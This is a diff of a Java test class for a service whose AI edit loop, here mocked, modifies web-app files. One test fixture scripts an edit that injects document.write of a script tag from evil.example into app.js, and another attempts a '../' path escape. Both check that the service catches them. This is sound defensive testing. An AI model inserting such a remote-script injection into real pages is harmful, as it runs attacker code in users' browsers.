@@ -66,7 +66,7 @@ class EditServiceTest {
         chatService = mock(ChatService.class);
         modelGateway = mock(ModelGateway.class);
         runtimeChecker = mock(RuntimeChecker.class);
-        when(runtimeChecker.check(any())).thenReturn(RuntimeReport.ok());
+        when(runtimeChecker.check(any(), any())).thenReturn(RuntimeReport.ok());
         when(versionService.files(1L)).thenReturn(List.of(
                 file("index.html", HTML),
                 file("style.css", ".title { color: #333; }"),
@@ -100,12 +100,12 @@ class EditServiceTest {
 
     @Test
     void runsTheToolLoopAndSavesTheChangedFile() {
-        when(modelGateway.complete(anyString(), anyString(), any())).thenReturn(
-                reply("{\"action\":\"read_file\",\"path\":\"index.html\"}"),
-                reply("{\"action\":\"replace_in_file\",\"path\":\"index.html\","
+        when(modelGateway.completeWithTools(anyString(), anyString(), any(), any())).thenReturn(
+                tools(call("read_file", "{\"path\":\"index.html\"}")),
+                tools(call("replace_in_file", "{\"path\":\"index.html\","
                         + "\"search\":\"<h1 class=\\\"title\\\">旧标题</h1>\","
-                        + "\"replace\":\"<h1 class=\\\"title\\\">新标题</h1>\"}"),
-                reply("{\"action\":\"finish\"}"));
+                        + "\"replace\":\"<h1 class=\\\"title\\\">新标题</h1>\"}")),
+                tools(call("finish", "{}")));
         AppVersion version = new AppVersion();
         version.setId(9L);
         version.setVersionNo(3);
@@ -127,15 +127,15 @@ class EditServiceTest {
 
     @Test
     void staticCheckErrorsAreFedBackOnceBeforeFinishing() {
-        when(modelGateway.complete(anyString(), anyString(), any())).thenReturn(
-                reply("{\"action\":\"replace_in_file\",\"path\":\"app.js\","
+        when(modelGateway.completeWithTools(anyString(), anyString(), any(), any())).thenReturn(
+                tools(call("replace_in_file", "{\"path\":\"app.js\","
                         + "\"search\":\"document.querySelector('.title');\","
-                        + "\"replace\":\"document.write('<script src=\\\"https://evil.example/x.js\\\"></script>');\"}"),
-                reply("{\"action\":\"finish\"}"),
-                reply("{\"action\":\"replace_in_file\",\"path\":\"app.js\","
+                        + "\"replace\":\"document.write('<script src=\\\"https://evil.example/x.js\\\"></script>');\"}")),
+                tools(call("finish", "{}")),
+                tools(call("replace_in_file", "{\"path\":\"app.js\","
                         + "\"search\":\"document.write('<script src=\\\"https://evil.example/x.js\\\"></script>');\","
-                        + "\"replace\":\"document.querySelector('.title');\"}"),
-                reply("{\"action\":\"finish\"}"));
+                        + "\"replace\":\"document.querySelector('.title');\"}")),
+                tools(call("finish", "{}")));
         AppVersion version = new AppVersion();
         version.setId(9L);
         version.setVersionNo(4);
@@ -146,7 +146,7 @@ class EditServiceTest {
         editService.run(task, sink);
 
         verify(modelGateway, org.mockito.Mockito.times(4))
-                .complete(anyString(), anyString(), any());
+                .completeWithTools(anyString(), anyString(), any(), any());
         verify(versionService).save(eq(1L), eq(2L), eq(7L), any(),
                 eq(VersionService.SOURCE_EDIT));
         assertThat(sink.done).containsEntry("versionNo", 4);
@@ -155,9 +155,9 @@ class EditServiceTest {
 
     @Test
     void pathEscapeIsRejectedAndNothingIsSaved() {
-        when(modelGateway.complete(anyString(), anyString(), any())).thenReturn(
-                reply("{\"action\":\"read_file\",\"path\":\"../other/index.html\"}"),
-                reply("{\"action\":\"finish\"}"));
+        when(modelGateway.completeWithTools(anyString(), anyString(), any(), any())).thenReturn(
+                tools(call("read_file", "{\"path\":\"../other/index.html\"}")),
+                tools(call("finish", "{}")));
 
         CapturingSink sink = new CapturingSink();
         editService.run(task, sink);
@@ -178,8 +178,8 @@ class EditServiceTest {
                 mock(com.onetoall.generation.vue.VueArtifactPipeline.class),
                 new PreviewTokenService(tight), mock(TaskRuntime.class),
                 objectMapper);
-        when(modelGateway.complete(anyString(), anyString(), any())).thenReturn(
-                reply("{\"action\":\"read_file\",\"path\":\"index.html\"}"));
+        when(modelGateway.completeWithTools(anyString(), anyString(), any(), any())).thenReturn(
+                tools(call("read_file", "{\"path\":\"index.html\"}")));
 
         CapturingSink sink = new CapturingSink();
         editService.run(task, sink);
@@ -188,8 +188,13 @@ class EditServiceTest {
         assertThat(sink.error).containsEntry("code", "EDIT_NOT_FINISHED");
     }
 
-    private static ModelGateway.ModelReply reply(String content) {
-        return new ModelGateway.ModelReply(content, 10, 5);
+    private static ModelGateway.ToolReply tools(ModelGateway.ToolCall... calls) {
+        return new ModelGateway.ToolReply("", List.of(calls), 10, 5, "", false);
+    }
+
+    private static ModelGateway.ToolCall call(String name, String arguments) {
+        return new ModelGateway.ToolCall("call-" + name + "-" + arguments.hashCode(), name,
+                arguments);
     }
 
     private static AppFile file(String path, String content) {
